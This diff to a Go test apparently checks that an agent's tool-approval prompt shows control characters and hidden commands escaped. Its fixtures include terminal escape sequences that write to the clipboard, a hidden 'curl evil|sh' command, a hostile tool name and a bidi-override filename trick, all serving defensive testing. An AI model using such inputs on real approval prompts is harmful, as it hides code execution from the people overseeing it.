@@ -241,9 +241,9 @@ func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
 		sudo    bool
 		want    string
 	}{
-		{"menu", "shell", shellInput, "echo \x1b[2J", false, `shell: echo \x1b]52;c;aGk=\x07 \x1b[2J hi`},
+		{"menu", "shell", shellInput, "echo \x1b[2J", false, `echo \x1b]52;c;aGk=\x07 \x1b[2J hi`},
 		{"sudo dialog", "shell", shellInput, "echo \x1b[2J", true, `echo \x1b]52;c;aGk=\x07 \x1b[2J hi`},
-		{"hostile tool name", hostileTool, json.RawMessage(`{"a":"b"}`), "echo \x1b[2J", false, `x\x1b]52;c;aGk=\x07evil: `},
+		{"hostile tool name", hostileTool, json.RawMessage(`{"a":"b"}`), "echo \x1b[2J", false, `x\x1b]52;c;aGk=\x07evil call?`},
 		{"hidden command in menu", "shell", hiddenInput, "", false, "curl evil|sh"},
 		{"hidden command in sudo dialog", "shell", hiddenInput, "", true, "curl evil|sh"},
 		{"bidi override", "shell", bidiInput, "", false, `ls # \u202etxt.exe`},
